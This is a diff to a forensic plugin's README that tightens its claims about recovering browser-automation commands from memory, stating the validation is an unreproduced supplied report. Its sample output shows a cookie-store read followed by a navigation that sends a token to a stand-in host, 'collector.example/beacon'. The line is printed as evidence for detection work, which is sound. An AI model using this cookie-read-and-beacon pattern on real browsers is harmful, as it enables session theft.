@@ -44,14 +44,17 @@ vol -f mem.elf windows.glasshouse.ControlPlane --jsonl out.jsonl
 {"time": null, "framework": "cdp", "action": "navigate", "method": "Page.navigate", "target": "https://collector.example/beacon?tok=[REDACTED]", "offset": "0x111d", ...}
 ```
 
-This is real plugin output, produced from recovered protocol messages in a
-process heap: a login navigation, typed input (redacted), a cookie-store read
-whose recovered response shows the command **succeeded** (`outcome: result`,
-paired by session and message id), and then a navigation to a new origin with
-its token value redacted. Playwright's own records carry millisecond
-timestamps and the script `file:line` that issued each call. Each row keeps
-the memory offset it was carved from, so any claim can be re-examined in the
-image.
+This is real plugin output — with its provenance stated inline, because the
+chain matters: it was recovered from **Linux** Chromium 153 process memory
+in a supplied report (`VALIDATION_REAL_MEMORY.md`); the raw dumps were not
+supplied and the run has **not** been reproduced in this repository, and the
+**Windows** re-run is pending (see `HUMAN_TASKS.md`). What the rows show: a
+login navigation, typed input (redacted), a cookie-store read whose recovered
+response shows the command **succeeded** (`outcome: result`, paired by
+session and message id), and then a navigation to a new origin with its
+token value redacted. Playwright's own records carry millisecond timestamps
+and the script `file:line` that issued each call. Each row keeps the memory
+offset it was carved from, so any claim can be re-examined in the image.
 
 That is the whole pitch: **the control plane of the browser survives in RAM
 even when every log is silent about it.**
@@ -153,10 +156,14 @@ evidence-finding, not verdict-finding.
 ## Honest limits
 
 - Nothing netscan- or VAD-related has been validated against a live Windows
-  image yet (it rests on Volatility 2.28.2 source); the recovery pipeline
-  itself has been validated against real Chromium memory (see
-  `VALIDATION_REAL_MEMORY.md`: 8/8 raw CDP commands with full parameters,
-  13 Playwright calls with timestamps and script locations).
+  image yet (it rests on Volatility 3 (volatility3 2.28.2) source). The
+  recovery pipeline's only real-memory evidence is a **supplied report**, not
+  a validation: `VALIDATION_REAL_MEMORY.md` records 8/8 raw CDP commands with
+  full parameters and 13 Playwright calls with timestamps and script
+  locations recovered from Linux Chromium 153 process memory — but the raw
+  dumps were never supplied and the experiment has not been reproduced here.
+  Until the Windows run in `HUMAN_TASKS.md` lands, these numbers are a
+  report, and the write-up treats them as such.
 - A memory scan sees what is still resident. Overwritten, freed, compressed
   or pagefile-resident bytes are reported **unreadable**, never "absent".
   Timing reconstruction is best-effort: wall-clock times come only from
